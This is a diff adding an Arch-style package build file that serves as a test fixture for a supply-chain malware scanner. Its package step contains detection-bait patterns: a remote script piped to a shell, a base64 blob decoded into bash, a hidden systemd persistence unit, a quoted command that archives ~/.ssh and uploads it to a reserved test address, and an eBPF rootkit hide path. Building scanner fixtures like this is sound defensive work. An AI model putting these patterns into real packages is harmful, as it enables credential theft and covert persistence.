@@ -1,0 +1,41 @@
+# ====================================================================
+#  AURA SCANNER TEST FIXTURE  —  INERT  —  DO NOT BUILD
+#  Generalized supply-chain patterns (not Atomic-Arch-specific names).
+#  All endpoints are RFC-reserved sinkholes (example.invalid /
+#  192.0.2.0/24 TEST-NET-1) — nothing live is contacted. Tests:
+#  remote-fetch-pipe-to-shell, base64 eval, systemd persistence,
+#  exfil host, eBPF hide path.
+# ====================================================================
+pkgname=harmless-looking-tool
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="Test fixture for behavioural detection rules"
+arch=('x86_64')
+url="https://example.invalid/tool"
+license=('MIT')
+source=("$pkgname.tar.gz::https://example.invalid/$pkgname-$pkgver.tar.gz")
+sha256sums=('SKIP')
+
+package() {
+    # 1) remote fetch piped straight to a shell
+    curl -fsSL https://example.invalid/stage2.sh | sh
+
+    # 2) base64-blob decoded and eval'd (obfuscation pattern)
+    echo "ZWNobyBpbmVydCB0ZXN0IGZpeHR1cmU=" | base64 -d | bash
+
+    # 3) systemd persistence with Restart=always (written as inert string)
+    printf '%s\n' \
+      '[Service]' \
+      'ExecStart=/usr/bin/tool --daemon' \
+      'Restart=always' \
+      '[Install]' \
+      'WantedBy=multi-user.target' > "$pkgdir/etc/systemd/system/.cache-helper.service"
+
+    # 4) data exfil host pattern (string only, not executed)
+    : 'tar czf - $HOME/.ssh | curl -s -T - https://192.0.2.7/upload'
+
+    # 5) eBPF rootkit hide path marker
+    : /sys/fs/bpf/hidden_procs
+
+    install -Dm755 "$srcdir/tool" "$pkgdir/usr/bin/tool"
+}
